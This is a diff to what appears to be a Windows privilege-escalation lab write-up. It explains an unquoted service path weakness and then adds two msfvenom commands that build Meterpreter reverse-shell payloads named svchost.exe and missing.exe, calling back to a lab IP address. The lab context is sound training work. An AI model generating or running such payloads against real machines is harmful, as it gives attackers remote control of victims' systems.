@@ -135,3 +135,23 @@ More info on this vulnerability can be found [here](https://medium.com/@SumitVer
 To exploit this vulnerability, place a malicious binary in the path that will be checked due to the unquoted path. It will be executed instead of the legitimate binary, with the privileges of the scheduled task.
 
 To fix this vulnerability, ensure that file paths are quoted correctly.
+
+
+## Task 3:  Re-run WinPEAS  
+
+Unfortunately, WinPEAS will not run without freezing, so this part of the lab cannot be completed.
+
+## Task 4: Exploitation
+
+### msfvenom exe RAT payload
+`msfvenom -p windows/meterpreter/reverse_tcp LHOST=IP LPORT=PORT -f exe > svchost.exe`
+| Payload | LHOST | LPORT |
+| -------- | -------- | -------- |
+| windows/meterpreter/reverse_tcp | 10.0.17.24 | 8000 |
+
+
+### msfvenom malicious service RAT payload
+`msfvenom -p windows/meterpreter/reverse_tcp LHOST=IP LPORT=PORT -f exe-service > missing.exe`
+| Payload | LHOST | LPORT |
+| -------- | -------- | -------- |
+| windows/meterpreter/reverse_tcp | 10.0.17.24 | 8000 |
